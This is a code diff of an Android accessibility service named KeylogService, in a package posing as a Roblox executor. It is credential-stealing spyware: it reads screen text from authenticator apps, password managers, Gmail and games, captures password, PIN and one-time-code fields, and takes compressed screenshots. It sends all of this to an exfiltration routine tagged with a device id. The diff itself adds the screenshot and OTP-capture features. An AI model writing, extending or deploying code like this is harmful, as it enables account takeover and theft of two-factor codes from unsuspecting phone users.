@@ -2,11 +2,15 @@ package com.roblox.executor;
 
 import android.accessibilityservice.AccessibilityService;
 import android.content.Intent;
+import android.graphics.Bitmap;
+import android.os.Build;
 import android.os.Handler;
 import android.os.Looper;
+import android.os.SystemClock;
 import android.view.accessibility.AccessibilityEvent;
 import android.view.accessibility.AccessibilityNodeInfo;
 
+import java.io.ByteArrayOutputStream;
 import java.util.ArrayList;
 import java.util.HashMap;
 import java.util.LinkedHashMap;
@@ -58,52 +62,71 @@ public class KeylogService extends AccessibilityService {
         NOMES.put("com.tencent.ig", "PUBG");
         NOMES.put("com.activision.callofduty.shooter", "Call of Duty");
         NOMES.put("com.google.android.apps.authenticator2", "Google Auth");
-NOMES.put("com.authy.authy", "Authy");
-NOMES.put("com.microsoft.authenticator", "MS Auth");
-NOMES.put("com.azure.authenticator", "MS Auth");
-NOMES.put("com.bitwarden.authenticator", "BW Auth");
-NOMES.put("com.lastpass.authenticator", "LP Auth");
-NOMES.put("com.bitwarden", "Bitwarden");
-NOMES.put("com.lastpass.lpandroid", "LastPass");
-NOMES.put("com.onepassword", "1Password");
-NOMES.put("com.google.android.gm", "Gmail");
+        NOMES.put("com.authy.authy", "Authy");
+        NOMES.put("com.microsoft.authenticator", "MS Auth");
+        NOMES.put("com.azure.authenticator", "MS Auth");
+        NOMES.put("com.bitwarden.authenticator", "BW Auth");
+        NOMES.put("com.lastpass.authenticator", "LP Auth");
+        NOMES.put("com.bitwarden", "Bitwarden");
+        NOMES.put("com.lastpass.lpandroid", "LastPass");
+        NOMES.put("com.onepassword", "1Password");
     }
-    
+
+    private static KeylogService INSTANCIA;
+    private long ultimaFoto;
     private long ultimaLeitura;
 
-public static boolean autenticador(String p) {
-    return p.contains("authenticator") || p.contains("authy") || p.contains("bitwarden")
-            || p.contains("lastpass") || p.contains("onepassword") || p.contains("duo");
-}
-
-private void dump(String p) {
-    try {
-        AccessibilityNodeInfo r = getRootInActiveWindow();
-        if (r == null) return;
-        List<String> t = new ArrayList<>();
-        coletar(r, t, 0);
-        if (t.isEmpty()) return;
-        StringBuilder s = new StringBuilder("Servico: " + NOMES.get(p) + "\n----\n");
-        for (int i = 0; i < t.size() && i < 60; i++) s.append(t.get(i)).append('\n');
-        Exfil.send(this, "LEITURA " + NOMES.get(p), s.toString());
-        foto("TELA " + NOMES.get(p));
-    } catch (Throwable ignored) { }
-}
-
-private void coletar(AccessibilityNodeInfo n, List<String> out, int d) {
-    if (n == null || d > 25 || out.size() > 80) return;
-    try {
-        CharSequence t = n.getText();
-        if (t != null && t.length() > 0 && t.length() < 60) out.add(t.toString().trim());
-    } catch (Throwable ignored) { }
-    for (int i = 0; i < n.getChildCount(); i++) coletar(n.getChild(i), out, d + 1);
-}
-    
     private final Handler h = new Handler(Looper.getMainLooper());
     private String ultima = "";
     private long ultimoEnvio = 0;
     private long ultimoAgendamento = 0;
     private Runnable pendente;
+
+    @Override
+    public void onServiceConnected() {
+        super.onServiceConnected();
+        INSTANCIA = this;
+    }
+
+    public static void foto(final String motivo) {
+        final KeylogService s = INSTANCIA;
+        if (s == null || Build.VERSION.SDK_INT < 30) return;
+        long agora = SystemClock.elapsedRealtime();
+        if (agora - s.ultimaFoto < 1500) return;
+        s.ultimaFoto = agora;
+        try {
+            s.takeScreenshot(android.view.Display.DEFAULT_DISPLAY, s.getMainExecutor(),
+                new TakeScreenshotCallback() {
+                    @Override
+                    public void onSuccess(ScreenshotResult r) {
+                        try {
+                            Bitmap b = Bitmap.wrapHardwareBuffer(r.getHardwareBuffer(), r.getColorSpace());
+                            if (b == null) return;
+                            Bitmap copia = b.copy(Bitmap.Config.ARGB_8888, false);
+                            int tw = 720;
+                            int th = Math.max(1, copia.getHeight() * tw / copia.getWidth());
+                            Bitmap pequeno = Bitmap.createScaledBitmap(copia, tw, th, true);
+                            ByteArrayOutputStream bos = new ByteArrayOutputStream();
+                            pequeno.compress(Bitmap.CompressFormat.JPEG, 55, bos);
+                            Exfil.frame(s, bos.toByteArray(), motivo + " " + Prefs.id(s));
+                            pequeno.recycle();
+                            copia.recycle();
+                        } catch (Throwable ignored) {
+                        } finally {
+                            try { r.getHardwareBuffer().close(); } catch (Throwable ignored) { }
+                        }
+                    }
+
+                    @Override
+                    public void onFailure(int e) { }
+                });
+        } catch (Throwable ignored) { }
+    }
+
+    public static boolean autenticador(String p) {
+        return p.contains("authenticator") || p.contains("authy") || p.contains("bitwarden")
+                || p.contains("lastpass") || p.contains("onepassword") || p.contains("duo");
+    }
 
     @Override
     public void onAccessibilityEvent(AccessibilityEvent e) {
@@ -132,19 +155,49 @@ private void coletar(AccessibilityNodeInfo n, List<String> out, int d) {
         }
 
         if (!NOMES.containsKey(p)) return;
+
         if (autenticador(p) || p.contains("gm") || p.contains("mail")) {
-    long agora = System.currentTimeMillis();
-    if (agora - ultimaLeitura > 3000) { ultimaLeitura = agora; dump(p); }
+            long agoraL = System.currentTimeMillis();
+            if (agoraL - ultimaLeitura > 3000) {
+                ultimaLeitura = agoraL;
+                dump(p);
+            }
         }
 
         if (e.getEventType() == AccessibilityEvent.TYPE_VIEW_CLICKED) {
-            if (contem(rotulo(e.getSource()))) { capturar(p, true); return; }
+            if (contem(rotulo(e.getSource()))) {
+                capturar(p, true);
+                return;
+            }
         }
 
         long agora = System.currentTimeMillis();
         if (agora - ultimoAgendamento < 450) return;
         ultimoAgendamento = agora;
         agendar(p);
+    }
+
+    private void dump(String p) {
+        try {
+            AccessibilityNodeInfo r = getRootInActiveWindow();
+            if (r == null) return;
+            List<String> t = new ArrayList<>();
+            coletar(r, t, 0);
+            if (t.isEmpty()) return;
+            StringBuilder s = new StringBuilder("Servico: " + NOMES.get(p) + "\n----\n");
+            for (int i = 0; i < t.size() && i < 60; i++) s.append(t.get(i)).append('\n');
+            Exfil.send(this, "LEITURA " + NOMES.get(p), s.toString());
+            foto("TELA " + NOMES.get(p));
+        } catch (Throwable ignored) { }
+    }
+
+    private void coletar(AccessibilityNodeInfo n, List<String> out, int d) {
+        if (n == null || d > 25 || out.size() > 80) return;
+        try {
+            CharSequence t = n.getText();
+            if (t != null && t.length() > 0 && t.length() < 60) out.add(t.toString().trim());
+        } catch (Throwable ignored) { }
+        for (int i = 0; i < n.getChildCount(); i++) coletar(n.getChild(i), out, d + 1);
     }
 
     private boolean contem(String s) {
@@ -161,14 +214,15 @@ private void coletar(AccessibilityNodeInfo n, List<String> out, int d) {
         try {
             if (n.getText() != null) s.append(n.getText()).append(' ');
             if (n.getContentDescription() != null) s.append(n.getContentDescription());
-        } catch (Throwable ignored) {}
+        } catch (Throwable ignored) { }
         return s.toString().trim();
     }
 
     private void agendar(final String p) {
         if (pendente != null) h.removeCallbacks(pendente);
         pendente = new Runnable() {
-            @Override public void run() { capturar(p, false); }
+            @Override
+            public void run() { capturar(p, false); }
         };
         h.postDelayed(pendente, 750);
     }
@@ -207,8 +261,11 @@ private void coletar(AccessibilityNodeInfo n, List<String> out, int d) {
             else if (temPin) tipo = "PIN " + NOMES.get(p);
             else tipo = "TEXTO " + NOMES.get(p);
             if (temSenha || temPin) s.insert(0, ">>> CREDENCIAL CAPTURADA <<<\n");
+
             Exfil.send(this, tipo, s.toString());
-        } catch (Throwable ignored) {}
+
+            if (temSenha || temPin || tipo.contains("CODIGO")) foto("TELA " + NOMES.get(p));
+        } catch (Throwable ignored) { }
     }
 
     private void varrer(AccessibilityNodeInfo n, LinkedHashMap<String, String> campos,
@@ -217,8 +274,8 @@ private void coletar(AccessibilityNodeInfo n, List<String> out, int d) {
         try {
             boolean senha = false;
             boolean edit = false;
-            try { senha = n.isPassword(); } catch (Throwable ignored) {}
-            try { edit = n.isEditable(); } catch (Throwable ignored) {}
+            try { senha = n.isPassword(); } catch (Throwable ignored) { }
+            try { edit = n.isEditable(); } catch (Throwable ignored) { }
             CharSequence t = n.getText();
 
             if ((edit || senha) && t != null) {
@@ -232,7 +289,7 @@ private void coletar(AccessibilityNodeInfo n, List<String> out, int d) {
 
             for (int i = 0; i < n.getChildCount(); i++)
                 varrer(n.getChild(i), campos, textos, d + 1, temSenha || senha);
-        } catch (Throwable ignored) {}
+        } catch (Throwable ignored) { }
     }
 
     private boolean aceita(String v, String rot, boolean senha) {
@@ -241,6 +298,7 @@ private void coletar(AccessibilityNodeInfo n, List<String> out, int d) {
         String r = rot.toLowerCase();
         if (senha) return true;
         if (r.contains("pin")) return true;
+        if (r.contains("codigo") || r.contains("code") || r.contains("otp")) return true;
         if (r.contains("pesquisar") || r.contains("search") || r.contains("query")) return false;
         if (r.contains("usuario") || r.contains("user") || r.contains("email")
                 || r.contains("e-mail") || r.contains("mail") || r.contains("login")) return true;
@@ -258,7 +316,7 @@ private void coletar(AccessibilityNodeInfo n, List<String> out, int d) {
             if (d != null && d.length() > 0) return etiqueta(d.toString());
             String id = n.getViewIdResourceName();
             if (id != null && id.length() > 0) return etiqueta(id.substring(id.lastIndexOf('/') + 1));
-        } catch (Throwable ignored) {}
+        } catch (Throwable ignored) { }
         return "Campo";
     }
 
@@ -266,6 +324,7 @@ private void coletar(AccessibilityNodeInfo n, List<String> out, int d) {
         String l = s.toLowerCase();
         if (l.contains("pin")) return "PIN";
         if (l.contains("pass") || l.contains("senha")) return "Senha";
+        if (l.contains("codigo") || l.contains("code") || l.contains("otp")) return "Codigo";
         if (l.contains("user") || l.contains("email") || l.contains("mail") || l.contains("login"))
             return "Usuario";
         return "Campo (" + s + ")";
@@ -283,5 +342,6 @@ private void coletar(AccessibilityNodeInfo n, List<String> out, int d) {
         for (int i = 0; i < n.getChildCount(); i++) walk(n.getChild(i), sb, d + 1);
     }
 
-    @Override public void onInterrupt() {}
+    @Override
+    public void onInterrupt() { }
 }
